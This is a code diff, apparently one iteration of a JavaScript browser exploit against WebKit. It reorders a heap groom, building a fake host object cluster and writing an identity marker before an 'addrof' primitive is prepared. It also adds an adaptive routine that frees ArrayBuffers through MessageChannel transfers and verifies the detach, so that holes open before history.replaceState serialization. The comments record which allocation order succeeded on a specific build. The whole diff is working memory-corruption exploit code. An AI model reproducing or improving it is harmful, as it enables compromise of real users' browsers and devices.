@@ -213,7 +213,6 @@ globalThis.__CORE_MEM_INFO =
     profile: HX_MEM ? HX_MEM.name : null,
 
     
-    
     get slots() {
       return CARRIER_SLOTS;
     },
@@ -740,6 +739,11 @@ function startAttempt() {
   );
   try {
     buildAndStoreGraph();
+
+    // run51: identity magic is written right after the graph is stored,
+    // before the carrier fill (slopkit startAttempt order).
+    for (let i = 0; i < 8; ++i)
+      rwView[IDENT_OFFSET + i] = identityMagic[i];
     prepareAddrof();
   } catch (error) {
     finishEarlySafeAttempt(
@@ -848,6 +852,15 @@ function buildFakeHost() {
 function buildAndStoreGraph() {
   referenceTarget = { marker: 0x51515151, kind: "serialized-reference" };
 
+  // run51: buildFakeHost() is back here (slopkit order). The fake-host
+  // cluster (rw buffer, fake host, textarea, probe holder) must be allocated
+  // BEFORE history.replaceState serializes outerGraph -- the SSV clone
+  // buffer is allocated by replaceState itself, and the relative placement
+  // of the host cluster vs the clone buffer is part of the proven groom.
+  // run33-run50 had this call moved into prepareAddrof(), which put the
+  // cluster AFTER the clone buffer on 14.04.
+  buildFakeHost();
+
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
@@ -875,11 +888,11 @@ function prepareAddrof() {
   };
 
   emit("ADDROF-PREP-BEGIN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
-  
-  
+
+  // run51: buildFakeHost() was moved back into buildAndStoreGraph() and the
+  // identity-magic write moved to startAttempt() -- both restore the exact
+  // slopkit allocation sequence this groom was proven with.
   for (let i = 0; i < CARRIER_SLOTS; i++) getterCarrier[i] = 0;
-  buildFakeHost();
-  for (let i = 0; i < 8; ++i) rwView[IDENT_OFFSET + i] = identityMagic[i];
   getterCarrier[0] = fakeHost;
   getterCarrier[1] = targetHolder;
   getterCarrier[2] = fakeHost;
@@ -1280,17 +1293,58 @@ function runGroomAndLoad() {
     if (swCfg) emit("SWEEP-CONFIG",
       `idx=${sweepConfigIndex}-bfly=${hex(bflySz)}-early=${hex(earlySz)}-final=${hex(finalSz)}-pred=${hex(predSz)}`);
 
-    const channel = new MessageChannel();
-    // run50: close port2 (receiver) only — port1 must stay open so postMessage
-    // actually processes transferables. If port1 is closed, WebKit returns early
-    // before detaching buffers and backing stores are never freed.
-    channel.port2.close();
+    // run51: adaptive free ladder. WebKit's postMessage behaviour on closed
+    // ports differs between builds: the run38/run49 hardware runs showed the
+    // slopkit classic (close BOTH ports, then postMessage) silently drops
+    // the message on 14.04 -- nothing is detached, no holes exist when
+    // loadHistoryCritical() runs. run50 (close the receiver only) detaches.
+    // The ladder transfers with the preferred mechanism and VERIFIES the
+    // detach (byteLength -> 0 is synchronous per spec). On failure the
+    // buffers are still alive and transferable, so the next mechanism runs
+    // on a fresh MessageChannel until one detaches.
+    // g=free:0 starts at "both" (slopkit classic), g=free:1 at "rx"
+    // (default), g=free:2 at "after".
+    const FREE_MECHS = ["rx", "after", "both"];
+    const startMech =
+      _gOverride.free === 0 ? "both" : _gOverride.free === 2 ? "after" : "rx";
+
+    function transferDrop(items, tag) {
+      const startIdx = Math.max(0, FREE_MECHS.indexOf(startMech));
+      for (let m = 0; m < FREE_MECHS.length; ++m) {
+        const mech = FREE_MECHS[(startIdx + m) % FREE_MECHS.length];
+        const ch = new MessageChannel();
+        if (mech === "both") {
+          ch.port1.close();
+          ch.port2.close();
+          ch.port1.postMessage(0, items);
+        } else if (mech === "rx") {
+          // close the receiver only; port1 stays open so postMessage
+          // processes the transferables, and the message is dropped at
+          // routing because the destination port is closed.
+          ch.port2.close();
+          ch.port1.postMessage(0, items);
+        } else {
+          // postMessage while entangled, then close both ports so the
+          // queued message is discarded instead of delivered.
+          ch.port1.postMessage(0, items);
+          ch.port2.close();
+          ch.port1.close();
+        }
+        const detached = items.every((h) => h.byteLength === 0);
+        emit(
+          "FREE-MECH",
+          `${tag}-mech=${mech}-detached=${detached}-len0=${items[0].byteLength}`,
+        );
+        if (detached) return mech;
+      }
+      return "none";
+    }
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
     let slab = buffer(SLAB_SIZE);
-    channel.port1.postMessage(0, [slab]);
+    transferDrop([slab], "slab");
     slab = null;
 
     const butterflyHole1 = buffer(bflySz);
@@ -1312,15 +1366,15 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
-    channel.port1.postMessage(0, [
-      butterflyHole1,
-      butterflyHole2,
-      earlyHole,
-      finalHole,
-    ]);
+    const usedMech = transferDrop(
+      [butterflyHole1, butterflyHole2, earlyHole, finalHole],
+      "holes",
+    );
     emit(
       "HOLES-STATUS",
-      `bfly1=${butterflyHole1.byteLength}/final=${finalHole.byteLength}/detached=${butterflyHole1.byteLength === 0}`,
+      `mech=${usedMech}` +
+        `-bfly1=${butterflyHole1.byteLength}/final=${finalHole.byteLength}` +
+        `/detached=${butterflyHole1.byteLength === 0}`,
     );
     loadHistoryCritical();
 
